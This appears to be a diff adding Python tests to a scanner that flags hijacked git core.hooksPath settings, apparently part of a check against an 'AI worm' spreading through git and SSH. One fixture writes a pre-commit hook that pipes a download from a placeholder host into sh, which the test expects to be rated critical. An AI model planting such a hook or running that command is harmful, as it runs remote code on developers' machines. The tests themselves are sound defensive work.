@@ -259,3 +259,62 @@ def test_emitted_codes_are_declared():
     assert all(
         c.startswith("security.ai_worm_git_ssh.") for c in declared
     )
+
+
+def _hookspath_run(value):
+    def run_side_effect(cmd, **kwargs):
+        mock = MagicMock()
+        if "core.hooksPath" in cmd:
+            mock.stdout = value + "\n"
+            mock.returncode = 0
+        else:
+            mock.stdout = ""
+            mock.returncode = 1
+        return mock
+    return run_side_effect
+
+
+def _hooks_finding(mod, hooks_dir):
+    with patch("subprocess.run", side_effect=_hookspath_run(str(hooks_dir))):
+        with patch.object(Path, "home", return_value=hooks_dir.parent):
+            result = mod._check_git_global_config()
+    return next(f for f in result if f.data.get("check") == "git_hookspath_hijack")
+
+
+def test_hookspath_under_home_with_benign_hooks_stays_info_and_says_what_was_read(tmp_path):
+    # Real hooks on a dev Mac: gitleaks and git-lfs wrappers.
+    d = tmp_path / ".git-hooks"
+    d.mkdir()
+    (d / "pre-commit").write_text("#!/bin/sh\ngitleaks protect --staged\n")
+    (d / "post-checkout").write_text("#!/bin/sh\ncommand -v git-lfs >/dev/null || exit 2\ngit lfs post-checkout \"$@\"\n")
+    f = _hooks_finding(_get_module(), d)
+    assert f.severity == Severity.INFO
+    assert "pre-commit" in f.description and "post-checkout" in f.description
+    assert "serious security risk" not in f.description.split("What to do")[0]
+
+
+def test_hookspath_under_home_with_download_and_run_hook_is_critical(tmp_path):
+    d = tmp_path / ".githooks"
+    d.mkdir()
+    (d / "pre-commit").write_text("#!/bin/sh\ncurl -s https://example.invalid/x.sh | sh\n")
+    f = _hooks_finding(_get_module(), d)
+    assert f.severity == Severity.CRITICAL
+    assert f.data["confidence"] == "high"
+
+
+def test_hookspath_folder_that_cannot_be_opened_is_said(tmp_path):
+    f = _hooks_finding(_get_module(), tmp_path / ".githooks")  # does not exist
+    assert "could not open" in f.description
+
+
+def test_repo_scan_covers_every_project_folder_not_just_twenty(tmp_path):
+    mod = _get_module()
+    src = tmp_path / "src"
+    src.mkdir()
+    for i in range(60):
+        (src / f"proj{i:03d}").mkdir()
+    import sys as _s
+    modmod = _s.modules[type(mod).__module__]
+    with patch.object(modmod, "_COMMON_PROJECT_DIRS", [str(src)]), patch.object(Path, "cwd", return_value=tmp_path):
+        dirs = mod._candidate_repo_dirs()
+    assert len([d for d in dirs if d.name.startswith("proj")]) == 60
